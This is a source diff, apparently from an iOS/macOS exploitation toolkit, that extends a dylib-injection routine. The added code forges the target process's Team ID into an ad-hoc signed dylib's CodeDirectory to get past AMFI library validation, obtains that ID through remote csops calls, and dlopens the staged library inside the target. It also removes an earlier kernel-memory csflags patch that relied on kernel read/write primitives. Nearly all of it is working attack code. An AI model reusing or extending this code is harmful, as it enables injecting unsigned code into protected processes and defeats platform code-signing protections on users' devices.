@@ -11192,6 +11192,166 @@ cleanup:
 }
 
 
+static uint32_t RCDuoBE32(const uint8_t *p) {
+    return ((uint32_t)p[0] << 24) | ((uint32_t)p[1] << 16) |
+           ((uint32_t)p[2] << 8) | (uint32_t)p[3];
+}
+static void RCDuoPutBE32(uint8_t *p, uint32_t v) {
+    p[0] = (uint8_t)(v >> 24); p[1] = (uint8_t)(v >> 16);
+    p[2] = (uint8_t)(v >> 8); p[3] = (uint8_t)v;
+}
+static uint32_t RCDuoLE32(const uint8_t *p) {
+    return (uint32_t)p[0] | ((uint32_t)p[1] << 8) |
+           ((uint32_t)p[2] << 16) | ((uint32_t)p[3] << 24);
+}
+static void RCDuoPutLE32(uint8_t *p, uint32_t v) {
+    p[0] = (uint8_t)v; p[1] = (uint8_t)(v >> 8);
+    p[2] = (uint8_t)(v >> 16); p[3] = (uint8_t)(v >> 24);
+}
+
+/* Append a Team ID string to the embedded CodeDirectory of an ad-hoc signed
+ * dylib.  AMFI's library-validation check compares the mapped file's team ID
+ * (parsed from CS_CodeDirectory.teamOffset) against the mapping process's team
+ * ID; an ad-hoc signature normally has no team ID and is always rejected.
+ * The CodeDirectory itself is not covered by page hashes and ad-hoc signatures
+ * have no CMS to sign it, so adding the caller process's team ID keeps every
+ * page hash valid while satisfying the team-ID comparison. */
+static BOOL RCDuoPatchDylibTeamID(const uint8_t *payload, size_t payloadSize,
+                                  const char *teamID,
+                                  uint8_t **outPayload, size_t *outSize,
+                                  krw_log_block_t logger, NSError **error) {
+    if (!payload || payloadSize < 0x40 || !teamID || !teamID[0] ||
+        !outPayload || !outSize) {
+        if (error) *error = RCError(280,
+            @"team-id patch: invalid arguments");
+        return NO;
+    }
+    size_t teamLen = strlen(teamID);
+    if (teamLen == 0 || teamLen > 63) {
+        if (error) *error = RCError(280,
+            @"team-id patch: invalid team_id_length");
+        return NO;
+    }
+    uint32_t magic = RCDuoLE32(payload);
+    if (magic != 0xfeedfacfu) {
+        if (error) *error = RCError(280, [NSString stringWithFormat:
+            @"team-id patch: unsupported Mach-O magic=0x%08x", magic]);
+        return NO;
+    }
+    uint32_t ncmds = RCDuoLE32(payload + 16);
+    size_t lcOff = 32;
+    int64_t sigOff = -1;
+    uint32_t sigSize = 0;
+    for (uint32_t i = 0; i < ncmds; ++i) {
+        if (lcOff + 8 > payloadSize) break;
+        uint32_t cmd = RCDuoLE32(payload + lcOff);
+        uint32_t cmdsize = RCDuoLE32(payload + lcOff + 4);
+        if (cmdsize < 8 || lcOff + cmdsize > payloadSize) break;
+        if (cmd == 0x1du) {
+            if (cmdsize < 16) break;
+            sigOff = (int64_t)RCDuoLE32(payload + lcOff + 8);
+            sigSize = RCDuoLE32(payload + lcOff + 12);
+            break;
+        }
+        lcOff += cmdsize;
+    }
+    if (sigOff < 0 || sigSize < 0x30 ||
+        (uint64_t)sigOff + sigSize > payloadSize) {
+        if (error) *error = RCError(280,
+            @"team-id patch: LC_CODE_SIGNATURE missing or out of range");
+        return NO;
+    }
+    const uint8_t *sig = payload + sigOff;
+    if (RCDuoBE32(sig) != 0xfade0cc0u) {
+        if (error) *error = RCError(280, [NSString stringWithFormat:
+            @"team-id patch: unexpected signature magic=0x%08x",
+            RCDuoBE32(sig)]);
+        return NO;
+    }
+    uint32_t sigLen = RCDuoBE32(sig + 4);
+    uint32_t count = RCDuoBE32(sig + 8);
+    if (sigLen < 12 || sigLen > sigSize || count == 0 || count > 32 ||
+        12 + (uint64_t)count * 8 > sigLen) {
+        if (error) *error = RCError(280,
+            @"team-id patch: invalid embedded signature header");
+        return NO;
+    }
+    uint32_t cdOff = 0, cdLen = 0;
+    for (uint32_t i = 0; i < count; ++i) {
+        uint32_t type = RCDuoBE32(sig + 12 + i * 8);
+        uint32_t off = RCDuoBE32(sig + 12 + i * 8 + 4);
+        if (type == 0) {
+            if (off + 8 > sigLen) break;
+            cdOff = off;
+            cdLen = RCDuoBE32(sig + off + 4);
+            break;
+        }
+    }
+    if (!cdOff || !cdLen || (uint64_t)cdOff + cdLen > sigLen) {
+        if (error) *error = RCError(280,
+            @"team-id patch: CodeDirectory blob missing or invalid");
+        return NO;
+    }
+    const uint8_t *cd = sig + cdOff;
+    if (RCDuoBE32(cd) != 0xfade0c02u || cdLen < 0x40) {
+        if (error) *error = RCError(280,
+            @"team-id patch: invalid CodeDirectory magic");
+        return NO;
+    }
+    uint32_t cdVersion = RCDuoBE32(cd + 8);
+    if (cdVersion < 0x20100u) {
+        if (error) *error = RCError(280, [NSString stringWithFormat:
+            @"team-id patch: CodeDirectory version 0x%x lacks teamOffset",
+            cdVersion]);
+        return NO;
+    }
+    uint32_t addLen = (uint32_t)teamLen + 1;
+    uint64_t oldCdEnd = (uint64_t)cdOff + cdLen;
+    uint32_t newSigLen = sigLen + addLen;
+    if ((uint64_t)sigOff + newSigLen > payloadSize ||
+        newSigLen > sigSize + (uint32_t)(payloadSize - sigOff - sigSize)) {
+        if (error) *error = RCError(280,
+            @"team-id patch: no room for appended team ID");
+        return NO;
+    }
+    uint8_t *tmp = malloc(newSigLen);
+    uint8_t *out = malloc(payloadSize);
+    if (!tmp || !out) {
+        free(tmp); free(out);
+        if (error) *error = RCError(280,
+            @"team-id patch: allocation failed");
+        return NO;
+    }
+    memcpy(out, payload, payloadSize);
+    /* Copy header/index and CodeDirectory, then patch CD length + teamOffset
+     * and append the team string; finally shift trailing blobs. */
+    memcpy(tmp, sig, cdOff);
+    memcpy(tmp + cdOff, cd, cdLen);
+    RCDuoPutBE32(tmp + cdOff + 4, cdLen + addLen);
+    RCDuoPutBE32(tmp + cdOff + 48, cdLen);
+    memcpy(tmp + oldCdEnd, teamID, addLen);
+    size_t tailStart = (size_t)oldCdEnd;
+    size_t tailLen = sigLen - tailStart;
+    memcpy(tmp + tailStart + addLen, sig + tailStart, tailLen);
+    RCDuoPutBE32(tmp + 4, newSigLen);
+    for (uint32_t i = 0; i < count; ++i) {
+        uint8_t *entry = tmp + 12 + i * 8;
+        uint32_t type = RCDuoBE32(entry);
+        uint32_t off = RCDuoBE32(entry + 4);
+        if (type == 0) continue;
+        if (off >= oldCdEnd) RCDuoPutBE32(entry + 4, off + addLen);
+    }
+    memcpy(out + sigOff, tmp, newSigLen);
+    free(tmp);
+    RCLog(logger,
+          @"RC DUO INJECT dylib_patch team=%@ old_cd=%u new_cd=%u old_sig=%u new_sig=%u version=0x%x",
+          [NSString stringWithUTF8String:teamID] ?: @"<bad>",
+          cdLen, cdLen + addLen, sigLen, newSigLen, cdVersion);
+    *outPayload = out;
+    *outSize = payloadSize;
+    return YES;
+}
+
 static BOOL RCDuoInjectDylibBodyLocal(
     RCDuoPACSigner *signer, uint64_t targetThread,
     uint64_t targetOriginalOptions, mach_port_t exceptionPort,
@@ -11206,11 +11366,15 @@ static BOOL RCDuoInjectDylibBodyLocal(
     uint64_t csflagsPA = 0, csflagsAlias = 0;
     uint32_t originalFlags = 0, patchedFlags = 0;
     uint64_t setjmpFn = 0, mallocFn = 0, getenvFn = 0, strlenFn = 0;
-    uint64_t dlopenFn = 0, dlerrorFn = 0;
+    uint64_t dlopenFn = 0, dlerrorFn = 0, csopsFn = 0;
     uint64_t scratch = 0, pathBuffer = 0, envPtr = 0, callResult = 0;
     uint64_t handle = 0, envLength = 0, envLength2 = 0;
     char envBuf[320] = {0};
     char pathBuf[512] = {0};
+    char teamID[80] = {0};
+    uint8_t *patchedPayload = NULL;
+    const uint8_t *stagePayload = payload;
+    size_t stagePayloadSize = payloadSize;
     uint8_t table[0x20];
     memset(table, 0, sizeof(table));
 
@@ -11218,7 +11382,8 @@ static BOOL RCDuoInjectDylibBodyLocal(
         !RCDuoResolveRemoteSymbol("getenv", &getenvFn, &operationError) ||
         !RCDuoResolveRemoteSymbol("strlen", &strlenFn, &operationError) ||
         !RCDuoResolveRemoteSymbol("dlopen", &dlopenFn, &operationError) ||
-        !RCDuoResolveRemoteSymbol("dlerror", &dlerrorFn, &operationError)) {
+        !RCDuoResolveRemoteSymbol("dlerror", &dlerrorFn, &operationError) ||
+        !RCDuoResolveRemoteSymbol("csops", &csopsFn, &operationError)) {
         goto cleanup;
     }
     if (!RCDuoResolveRemoteSymbol("setjmp", &setjmpFn, NULL)) {
@@ -11239,6 +11404,68 @@ static BOOL RCDuoInjectDylibBodyLocal(
     if (!RCDuoRemoteSpill(signer, targetThread, targetOriginalOptions,
             exceptionPort, pending, pendingActive, scratch, table,
             sizeof(table), setjmpFn, logger, &operationError)) goto cleanup;
+    /* Query the target's code-signing identity through its own csops before
+     * touching it.  CS_OPS_TEAMID(14) returns an 8-byte big-endian header
+     * followed by the NUL-terminated Team ID; CS_OPS_STATUS(0) and
+     * CS_OPS_VALIDATION_CATEGORY(17) are 32-bit words. */
+    {
+        uint64_t statusBuf = scratch + 0x100;
+        uint64_t catBuf = scratch + 0x110;
+        uint64_t teamBuf = scratch + 0x120;
+        uint8_t statusBytes[8] = {0};
+        uint8_t catBytes[8] = {0};
+        uint8_t teamBytes[32] = {0};
+        uint64_t statusRet = 0, catRet = 0, teamRet = 0;
+        BOOL statusOK = RCDuoCallRemote(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending, pendingActive,
+                csopsFn, (uint64_t)(uint32_t)targetPID, 0, statusBuf, 4,
+                &statusRet, logger, &operationError, @"local-csops-status") &&
+            RCDuoReadTargetMemoryViaAperture(targetProc, statusBuf,
+                statusBytes, 4, logger, NULL);
+        BOOL catOK = RCDuoCallRemote(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending, pendingActive,
+                csopsFn, (uint64_t)(uint32_t)targetPID, 17, catBuf, 4,
+                &catRet, logger, &operationError,
+                @"local-csops-validation-category") &&
+            RCDuoReadTargetMemoryViaAperture(targetProc, catBuf,
+                catBytes, 4, logger, NULL);
+        BOOL teamOK = RCDuoCallRemote(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending, pendingActive,
+                csopsFn, (uint64_t)(uint32_t)targetPID, 14, teamBuf, 64,
+                &teamRet, logger, &operationError, @"local-csops-teamid") &&
+            RCDuoReadTargetMemoryViaAperture(targetProc, teamBuf,
+                teamBytes, 32, logger, NULL);
+        uint32_t statusVal = statusOK ? RCDuoLE32(statusBytes) : 0;
+        uint32_t catVal = catOK ? RCDuoLE32(catBytes) : 0xff;
+        RCLog(logger,
+              @"RC DUO INJECT csops status_ok=%d ret=0x%llx flags=0x%08x cat_ok=%d ret=0x%llx category=%u team_ok=%d ret=0x%llx",
+              statusOK, (unsigned long long)statusRet, statusVal,
+              catOK, (unsigned long long)catRet, catVal,
+              teamOK, (unsigned long long)teamRet);
+        if (!teamOK) {
+            if (!operationError) operationError = RCError(281,
+                @"target csops(CS_OPS_TEAMID) failed");
+            goto cleanup;
+        }
+        teamBytes[sizeof(teamBytes) - 1] = 0;
+        size_t idLen = strnlen((const char *)teamBytes + 8,
+                               sizeof(teamBytes) - 8);
+        if (idLen == 0 || idLen >= sizeof(teamID)) {
+            operationError = RCError(281,
+                @"target Team ID was empty or too long");
+            goto cleanup;
+        }
+        memcpy(teamID, teamBytes + 8, idLen);
+        teamID[idLen] = 0;
+        RCLog(logger, @"RC DUO INJECT target team=%@ category=%u flags=0x%08x",
+              [NSString stringWithUTF8String:teamID] ?: @"<bad>",
+              catVal, statusVal);
+        if (!RCDuoPatchDylibTeamID(payload, payloadSize, teamID,
+                &patchedPayload, &stagePayloadSize, logger, &operationError)) {
+            goto cleanup;
+        }
+        stagePayload = patchedPayload;
+    }
     if (!RCDuoCallRemote(signer, targetThread, targetOriginalOptions,
             exceptionPort, pending, pendingActive, getenvFn,
             scratch + 0x10, 0, 0, 0, &envPtr, logger, &operationError,
@@ -11281,7 +11508,7 @@ static BOOL RCDuoInjectDylibBodyLocal(
              envBuf[envLength2 - 1] == '/' ? "" : "/", stageName);
     RCLog(logger,
           @"RC DUO INJECT local_stage path=%s target_pid=%d bytes=%zu tmpdir=%@",
-          pathBuf, targetPID, payloadSize,
+          pathBuf, targetPID, stagePayloadSize,
           [NSString stringWithUTF8String:envBuf] ?: @"<non-utf8>");
     struct stat dirSt;
     memset(&dirSt, 0, sizeof(dirSt));
@@ -11342,9 +11569,9 @@ static BOOL RCDuoInjectDylibBodyLocal(
         goto cleanup;
     }
     size_t staged = 0;
-    while (staged < payloadSize) {
-        ssize_t wrote = write(stageFD, payload + staged,
-                              payloadSize - staged);
+    while (staged < stagePayloadSize) {
+        ssize_t wrote = write(stageFD, stagePayload + staged,
+                              stagePayloadSize - staged);
         if (wrote > 0) {
             staged += (size_t)wrote;
             continue;
@@ -11354,10 +11581,10 @@ static BOOL RCDuoInjectDylibBodyLocal(
     }
     int stageWriteErrno = errno;
     close(stageFD);
-    if (staged != payloadSize) {
+    if (staged != stagePayloadSize) {
         operationError = RCError(264, [NSString stringWithFormat:
             @"local payload write failed staged=%zu bytes=%zu errno=%d",
-            staged, payloadSize, stageWriteErrno]);
+            staged, stagePayloadSize, stageWriteErrno]);
         goto cleanup;
     }
     RCLog(logger,
@@ -11379,79 +11606,13 @@ static BOOL RCDuoInjectDylibBodyLocal(
             (const uint8_t *)(uintptr_t)pathBuf, strlen(pathBuf) + 1,
             setjmpFn, logger, &operationError)) goto cleanup;
 
-    if (!RCReadSessionBegin(&operationError,
-                            @"local csflags read")) goto cleanup;
-    readOK = RCRead64(targetProc + o->proc_ro, &rawRo,
-                      &operationError, @"local proc_ro");
-    if (readOK) {
-        ro = RCPointerForAccess(rawRo);
-        if (!RCIsKernelPointer(ro)) {
-            readOK = NO;
-            operationError = RCError(266,
-                @"target proc_ro pointer was invalid");
-        }
-    }
-    if (readOK) {
-        readOK = RCRead64(ro + 0x20, &originalQword,
-                          &operationError, @"local csflags qword");
-    }
-    if (readOK) {
-        uint64_t kernelPmap = UINT64_C(0xfffffff00b33cb90) +
-            krw_info().kernelSlide;
-        readOK = RCDuoWalkPmapVA(kernelPmap, ro + 0x20,
-                                 &csflagsPA, &csflagsAlias,
-                                 logger, &operationError);
-        if (readOK) {
-            uint64_t aliasQword = 0;
-            readOK = RCRead64(csflagsAlias, &aliasQword, &operationError,
-                              @"local csflags alias read") &&
-                aliasQword == originalQword;
-            if (!readOK && !operationError) {
-                operationError = RCError(266,
-                    @"proc_ro physical alias did not match expected value");
-            }
-        }
-    }
-    sessionEnded = RCReadSessionEnd(&sessionError,
-                                    @"local csflags read");
-    if (!sessionEnded && !operationError) operationError = sessionError;
-    if (!readOK || !sessionEnded) {
-        if (!operationError) operationError = RCError(266,
-            @"target proc_ro/csflags read failed");
-        goto cleanup;
-    }
-    originalFlags = (uint32_t)(originalQword >> 32);
-    patchedFlags = originalFlags & ~(UINT32_C(0x2000) | UINT32_C(0x10));
+    /* proc_ro lives in the ZC_READONLY zone: the ANE write primitive cannot
+     * store to it (the parser's indexed store faults on the RO mapping).  Skip
+     * the csflags patch and instead rely on the Team ID forged into the
+     * staged dylib's CodeDirectory matching the target process's Team ID. */
     RCLog(logger,
-          @"RC DUO INJECT csflags target_pid=%d proc=0x%016llx ro=0x%016llx before=0x%08x after=0x%08x clear_mask=0x00002010",
-          targetPID, targetProc, ro, originalFlags, patchedFlags);
-    if (patchedFlags != originalFlags) {
-        uint64_t patchedQword = (originalQword & UINT64_C(0xffffffff)) |
-            ((uint64_t)patchedFlags << 32);
-        if (!RCWrite64(csflagsAlias, patchedQword, &operationError,
-                       @"local csflags clear") ||
-            !RCQuiesceTransport(180000, logger, &operationError,
-                                @"local-csflags-clear")) {
-            goto cleanup;
-        }
-        csflagsPatched = YES;
-        if (!RCReadSessionBegin(&operationError,
-                                @"local csflags verify")) goto cleanup;
-        readOK = RCRead64(ro + 0x20, &readbackQword,
-                          &operationError, @"local csflags verify");
-        sessionError = nil;
-        sessionEnded = RCReadSessionEnd(&sessionError,
-                                        @"local csflags verify");
-        if (!sessionEnded && !operationError) operationError = sessionError;
-        if (!readOK || !sessionEnded || readbackQword != patchedQword) {
-            if (!operationError) operationError = RCError(267,
-                @"target csflags patch did not verify");
-            goto cleanup;
-        }
-        RCLog(logger,
-              @"RC DUO INJECT csflags_verified address=0x%016llx value=0x%016llx",
-              ro + 0x20, readbackQword);
-    }
+          @"RC DUO INJECT csflags_skip=1 reason=ro-zone team=%@",
+          [NSString stringWithUTF8String:teamID] ?: @"<bad>");
     if (!RCDuoCallRemote(signer, targetThread, targetOriginalOptions,
             exceptionPort, pending, pendingActive, dlopenFn,
             pathBuffer, 2, 0, 0, &handle, logger, &operationError,
@@ -11510,6 +11671,10 @@ cleanup:
         if (error) *error = reportedError;
         RCLog(logger, @"RC DUO INJECT FAIL target_pid=%d error=%@",
               targetPID, reportedError.localizedDescription ?: @"unknown");
+    }
+    if (patchedPayload) {
+        free(patchedPayload);
+        patchedPayload = NULL;
     }
     (void)callResult;
     return success;
